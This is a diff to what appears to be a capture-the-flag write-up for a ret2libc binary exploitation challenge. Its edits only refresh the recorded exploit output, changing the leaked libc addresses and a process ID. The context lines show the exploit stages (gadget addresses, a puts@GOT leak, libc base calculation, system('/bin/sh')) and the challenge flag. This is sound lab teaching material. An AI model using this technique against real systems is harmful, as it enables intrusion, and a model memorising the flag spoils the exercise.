@@ -123,8 +123,8 @@ protections: arch=amd64 RELRO=Partial canary=False NX=True PIE=False
     libc: /usr/lib/x86_64-linux-gnu/libc.so.6
     pop rdi; ret: 0x4011c5
 [*] Stage 1: puts(puts@GOT) then return to main
-    leaked puts address: 0x7f37902879d0
-    libc base: 0x7f3790200000
+    leaked puts address: 0x7f835d4879d0
+    libc base: 0x7f835d400000
 [*] Stage 2: system('/bin/sh') with gadgets from libc
     shell output: b'FLAG{leak_then_return_to_libc}\n'
 [+] FLAG: FLAG{leak_then_return_to_libc}
@@ -181,12 +181,12 @@ Output of the verified run:
 $ bash solves/s05_ret2libc.sh
 [*] offset 40 | pop rdi 0x00000000004011c5 | puts@plt 0x0000000000401060 | puts@got 0x0000000000404000 | main 0x00000000004011f9
 [*] libc /lib/x86_64-linux-gnu/libc.so.6: puts 0x00000000000879d0 system 0x0000000000058750 /bin/sh 0x1cb42f pop rdi 0x00000000000993d5
-[*] leaked puts 0x7f77014879d0 -> libc base 0x7f7701400000
+[*] leaked puts 0x7f83f04879d0 -> libc base 0x7f83f0400000
 FLAG{leak_then_return_to_libc}
 [+] FLAG: FLAG{leak_then_return_to_libc}
 
 [stderr]
-s05_ret2libc.sh: line 19:  2300 Segmentation fault      ./chall
+s05_ret2libc.sh: line 19: 11564 Segmentation fault      ./chall
 ```
 <!-- END demo-kali-output s05 -->
 
